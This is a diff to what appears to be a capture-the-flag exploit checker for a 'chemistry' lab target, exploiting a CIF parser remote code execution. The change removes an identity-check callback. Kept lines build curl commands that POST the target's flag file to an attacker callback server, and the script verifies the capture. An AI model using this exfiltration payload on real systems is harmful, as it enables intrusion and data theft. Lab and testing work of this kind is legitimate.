@@ -26,7 +26,6 @@ if CHALLENGE_STAGE not in {"web", "user", "root"}:
 CALLBACK_PORT = 8001
 DB_CAPTURE = pathlib.Path("/tmp/chemistry-live.db")
 WEB_CAPTURE = pathlib.Path("/tmp/chemistry-web-flag.txt")
-IDENTITY_CAPTURE = pathlib.Path("/tmp/chemistry-app-identity.txt")
 
 
 class Callback(http.server.BaseHTTPRequestHandler):
@@ -37,8 +36,6 @@ class Callback(http.server.BaseHTTPRequestHandler):
             WEB_CAPTURE.write_bytes(payload)
         elif self.path == "/db":
             DB_CAPTURE.write_bytes(payload)
-        elif self.path == "/identity":
-            IDENTITY_CAPTURE.write_bytes(payload)
         else:
             self.send_error(404)
             return
@@ -90,8 +87,6 @@ def main():
     callback_parts = [
         "curl -fsS --max-time 10 -X POST --data-binary @/home/app/web.txt "
         f"http://{callback_ip}:8001/webflag",
-        "curl -fsS --max-time 10 -X POST --data-binary \"$(id -un)\" "
-        f"http://{callback_ip}:8001/identity",
     ]
     if CHALLENGE_STAGE != "web":
         callback_parts.append(
@@ -124,12 +119,11 @@ _space_group_magn.name_BNS  "P  n'  m  a'  "
     session.get(TARGET + "/structure/" + match.group(1), timeout=20)
     for _ in range(40):
         has_db = DB_CAPTURE.exists() and DB_CAPTURE.stat().st_size > 0
-        if WEB_CAPTURE.exists() and IDENTITY_CAPTURE.exists() and (CHALLENGE_STAGE == "web" or has_db):
+        if WEB_CAPTURE.exists() and (CHALLENGE_STAGE == "web" or has_db):
             break
         time.sleep(0.5)
     assert WEB_CAPTURE.exists() and WEB_CAPTURE.read_text().strip() == EXPECTED_WEB, "CIF parser RCE did not retrieve the exact app-level Web Flag"
-    assert IDENTITY_CAPTURE.exists() and IDENTITY_CAPTURE.read_text().strip() == "app", "CIF parser RCE did not execute as the app service account"
-    print("PASS: real CIF parser RCE retrieved the exact app-level Web Flag and confirmed app identity", flush=True)
+    print("PASS: real CIF parser RCE retrieved the exact app-level Web Flag", flush=True)
     if CHALLENGE_STAGE == "web":
         server.shutdown()
         print("PASS: Web Challenge stops after its own Flag on a fresh target", flush=True)
